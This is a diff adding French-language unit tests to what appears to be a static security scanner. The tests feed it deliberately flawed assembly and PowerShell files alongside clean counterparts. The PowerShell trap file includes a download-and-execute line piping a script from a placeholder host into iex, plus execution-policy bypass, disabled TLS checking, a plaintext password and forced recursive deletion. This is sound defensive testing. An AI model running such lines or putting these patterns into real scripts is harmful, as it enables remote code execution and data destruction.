@@ -32,7 +32,7 @@ from bebitre import balayage, core, rapport  # noqa: E402
 from bebitre.etapes import etape1_secrets as e1  # noqa: E402
 from bebitre.etapes import etape2_defenses as e2  # noqa: E402
 from bebitre.etapes import etape3_attaques as e3  # noqa: E402
-from bebitre.etapes import lecture_c  # noqa: E402
+from bebitre.etapes import lecture_c, lecture_motifs  # noqa: E402
 
 JAMAIS = re.compile(r"(?!)")   # un motif qui ne trouve jamais rien
 
@@ -426,6 +426,105 @@ def test_assert_seulement_pour_la_securite():
 
     contre_epreuve("assert de sécurité", trouve,
                    lambda: casse(e2, "_MOTS_SECURITE", JAMAIS), propre)
+
+
+# ─────────────── LANGAGES LUS PAR MOTIFS (un piège, un jumeau propre) ───────────────
+def _langage(nom: str):
+    return next(l for l in lecture_motifs.LANGAGES if l.nom == nom)
+
+
+def epreuve_langage(nom, fichier, piege, attendus, propre):
+    """Pour un langage : le piège sort tous les indices attendus, le fichier propre
+    ne sort rien, et avec les motifs du langage vidés l'essai tombe."""
+    def trouve():
+        with dossier({fichier: piege}) as d:
+            c = " | ".join(categories(audit(d, (2,))))
+        manquants = [a for a in attendus if f"{nom} : {a}" not in c]
+        return not manquants
+
+    def se_tait():
+        with dossier({fichier: propre}) as d:
+            bruit = categories(audit(d, (2,)))
+        assert not bruit, f"{nom} : fausse alerte sur le fichier propre : {bruit}"
+        return True
+
+    @contextlib.contextmanager
+    def sans_motifs():
+        langage = _langage(nom)
+        with casse(langage, "motifs", []), casse(langage, "_filtre", JAMAIS):
+            yield
+
+    contre_epreuve(f"langage {nom}", trouve, sans_motifs, se_tait)
+
+
+def test_langage_assembleur():
+    piege = """# copie sans borne visible
+copie:
+    mov 12(%esp), %edi
+    mov 16(%esp), %esi
+    mov 20(%esp), %ecx
+    rep movsb
+    ret
+appel_systeme:
+    call *table_appels(,%eax,4)
+    iret
+.section .charge, "awx"
+"""
+    propre = """# le compteur est une constante, l'index est comparé
+remplir:
+    mov $1024, %ecx
+    rep stosl
+    ret
+appel_systeme:
+    cmp $NB_APPELS, %eax
+    jae mauvais_numero
+    call *table_appels(,%eax,4)
+    iret
+.section .text
+.section .data, "aw"
+# rep movsb dans un commentaire : ignoré
+"""
+    epreuve_langage("Assembleur", "noyau.S", piege,
+                    ["rep movs / rep stos sans borne visible", "saut par table sans borne visible",
+                     "section à la fois inscriptible et exécutable"], propre)
+
+
+def test_langage_powershell():
+    piege = """param([string]$Commande)
+Invoke-Expression $Commande
+(New-Object Net.WebClient).DownloadString('http://exemple.test/a.ps1') | iex
+Invoke-WebRequest https://exemple.test -SkipCertificateCheck
+$mdp = ConvertTo-SecureString 'Sup3rSecret' -AsPlainText -Force
+wsl -d Debian -- bash -c "cd '/mnt/c/Users/$env:USERNAME/Projet' && make"
+powershell -ExecutionPolicy Bypass -File autre.ps1
+Remove-Item -Recurse -Force $Dossier
+"""
+    propre = """# Invoke-Expression $x dans un commentaire : ignoré
+param([switch]$Test)
+$V = "$env:ProgramFiles\\Oracle\\VBoxManage.exe"
+function Invoke-Vm { & $V @args; if ($LASTEXITCODE -ne 0) { exit 1 } }
+if (-not (Test-Path $V)) { Write-Host "absent" -ForegroundColor Red; exit 1 }
+Invoke-Vm startvm $Nom --type gui | Out-Null
+wsl -d Debian -- bash -c "make test"
+Remove-Item -LiteralPath .\\build\\temp.txt
+$mdp = Read-Host -AsSecureString
+"""
+    epreuve_langage("PowerShell", "outil.ps1", piege,
+                    ["télécharge puis exécute", "Invoke-Expression sur une variable",
+                     "vérification TLS désactivée", "mot de passe en clair (ConvertTo-SecureString -AsPlainText)",
+                     "variable collée dans une commande d'un autre shell",
+                     "politique d'exécution contournée",
+                     "suppression récursive forcée d'un chemin variable"], propre)
+
+
+def test_script_sans_extension():
+    """Un script sans extension est reconnu par sa première ligne (#!)."""
+    def trouve():
+        with dossier({"lancer": "#!/usr/bin/env python3\nimport os\ndef f(x):\n    os.system('echo ' + x)\n"}) as d:
+            return any("os.system" in x for x in categories(audit(d, (2,))))
+
+    contre_epreuve("script sans extension (#!)", trouve,
+                   lambda: casse(e2, "_SHEBANGS", ()))
 
 
 # ──────────────────── PAS DE FAUX CALME (morceaux 1, 6, 8) ────────────────
